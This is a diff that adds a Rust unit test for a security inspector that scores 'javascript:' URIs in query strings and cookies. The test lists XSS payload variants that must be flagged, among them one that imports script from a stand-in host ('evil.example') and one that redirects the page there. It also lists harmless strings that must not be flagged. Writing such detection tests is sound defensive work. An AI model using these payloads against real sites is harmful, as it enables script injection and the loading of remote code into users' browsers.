@@ -2553,6 +2553,52 @@ mod tests {
         }
     }
 
+    /// A script URI's script is code wherever its call stands: after a comment and a line
+    /// break, after a statement, behind operators, parentheses or a keyword; an assignment
+    /// runs too. A script that is empty, a comment or `void(0)`, and prose that names the
+    /// language, run nothing.
+    #[test]
+    fn script_uris_with_code_anywhere_in_their_script_block() {
+        let w = Inspector::new();
+        let score =
+            |location: &str, v: &str| w.inspect_value(location, v, true).map_or(0.0, |f| f.score);
+        for v in [
+            "javascript://%0aalert(1)",
+            "javascript://x.example/%0d%0aprint()",
+            "javascript:1;alert(1)",
+            "javascript:0,alert(1)",
+            "javascript:!alert(1)",
+            "javascript:void alert(1)",
+            "javascript:typeof alert(1)",
+            "javascript:{alert(1)}",
+            "javascript:(alert)(1)",
+            "javascript:(()=>alert(1))()",
+            "javascript:alert?.(1)",
+            "javascript:await import('//evil.example/x.js')",
+            "javascript:location=name",
+            "javascript:location.href='//evil.example'",
+            "javascript:a=alert;a(1)",
+        ] {
+            assert!(score("query:url", v) >= 7.0, "{v}");
+            assert!(score("cookie:s_x", v) >= 7.0, "{v}");
+        }
+        for v in [
+            "javascript://",
+            "javascript:// see the docs",
+            "javascript:",
+            // `a=:` is a syntax error: nothing runs
+            "{ \"javascript:a=:,\":\"foo\" }",
+            "pid=home&oid=javascript:;&ot=A&oidt=1",
+            "pid=home&oid=javascript:void(0)&ot=A&x=f(1)",
+            "In JavaScript: x = 5 assigns five",
+            "JavaScript: (the language) is fun",
+            "Skills: JavaScript: 5 years, Python: 3 years",
+            "Learn JavaScript: new features in ES2024",
+        ] {
+            assert!(score("query:q", v) < 7.0, "{v}");
+        }
+    }
+
     /// Shapes, text, gradients, clips: inert. Anything that runs, loads, links, animates or
     /// could hide a CSS function in an escape: not.
     #[test]
